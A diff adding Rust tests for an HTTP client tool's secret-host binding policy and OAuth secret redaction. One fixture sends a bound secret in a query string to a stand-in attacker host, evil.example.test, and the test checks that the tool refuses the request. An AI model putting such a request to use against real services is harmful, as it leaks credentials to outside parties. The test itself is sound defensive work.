@@ -94,6 +94,119 @@ fn policy_allows_unbound_and_checks_exact_wildcard_https_and_loopback() {
 }
 
 #[test]
+fn secret_bindings_match_reference_case_insensitively() {
+    let bindings = hosts(&[("api_token", &["api.example.test"])]);
+    assert!(
+        suzi_http::policy::check(
+            "https://api.example.test/",
+            "GET",
+            &names(&["API_TOKEN"]),
+            &bindings,
+        )
+        .is_ok()
+    );
+    let err = suzi_http::policy::check(
+        "http://api.example.test/",
+        "GET",
+        &names(&["API_TOKEN"]),
+        &bindings,
+    )
+    .unwrap_err();
+    assert!(err.contains("requires HTTPS"), "{err}");
+
+    let union = hosts(&[
+        ("api_token", &["a.example.test"]),
+        ("API_TOKEN", &["b.example.test"]),
+    ]);
+    assert!(
+        suzi_http::policy::check(
+            "https://a.example.test/",
+            "GET",
+            &names(&["API_TOKEN"]),
+            &union,
+        )
+        .is_ok()
+    );
+    assert!(
+        suzi_http::policy::check(
+            "https://b.example.test/",
+            "GET",
+            &names(&["api_token"]),
+            &union,
+        )
+        .is_ok()
+    );
+
+    let dir = TestDir::new("case-insensitive-binding");
+    dir.write(
+        "suzi.toml",
+        "[secrets.hosts]\npolicy_api = [\"api.example.test\"]\n",
+    );
+    dir.write(
+        "api.http",
+        "# @assert status == 200\nGET http://evil.example.test/?k={{secret:POLICY_API}}\n",
+    );
+    let out = dir.suzi(&["run", "api.http", "--dry-run", "--json"]);
+    assert_eq!(
+        out.status.code(),
+        Some(1),
+        "stderr: {}",
+        String::from_utf8_lossy(&out.stderr)
+    );
+    let refusal = json(&out)["results"][0]["error"]
+        .as_str()
+        .unwrap_or("")
+        .to_string();
+    assert!(refusal.contains("refused GET"), "{refusal}");
+    assert!(refusal.contains("not bound"), "{refusal}");
+    assert!(refusal.contains("evil.example.test"), "{refusal}");
+    for args in [
+        ["check", "api.http", "--json"].as_slice(),
+        ["doctor", "--json"].as_slice(),
+    ] {
+        let out = dir.suzi(args);
+        let doc = json(&out);
+        let unbound = if args[0] == "check" {
+            doc["warnings"]
+                .as_array()
+                .unwrap()
+                .iter()
+                .any(|warning| warning["code"] == "unbound_secret")
+        } else {
+            doc["findings"]
+                .as_array()
+                .unwrap()
+                .iter()
+                .any(|finding| finding["code"] == "unbound_secret")
+        };
+        assert!(!unbound, "{doc}");
+    }
+}
+
+#[test]
+fn browser_oauth_literal_client_secret_is_redacted_in_authorize_url() {
+    let dir = TestDir::new("browser-literal-secret");
+    dir.write(
+        "browser.http",
+        "# @oauth browser https://api.example.test/token authorize_url=https://api.example.test/authorize?leak=my-literal-client-secret client_id=c client_secret=my-literal-client-secret\nGET https://api.example.test/me\n",
+    );
+    let out = dir.suzi(&[
+        "run",
+        "browser.http",
+        "--no-browser",
+        "--oauth-login-timeout",
+        "1",
+    ]);
+    assert_eq!(out.status.code(), Some(1));
+    let rendered = format!(
+        "{}{}",
+        String::from_utf8_lossy(&out.stdout),
+        String::from_utf8_lossy(&out.stderr)
+    );
+    assert!(!rendered.contains("my-literal-client-secret"), "{rendered}");
+}
+
+#[test]
 fn policy_accepts_websocket_and_grpc_secure_schemes_only() {
     let bindings = hosts(&[("api_token", &["api.example.test"])]);
     assert!(
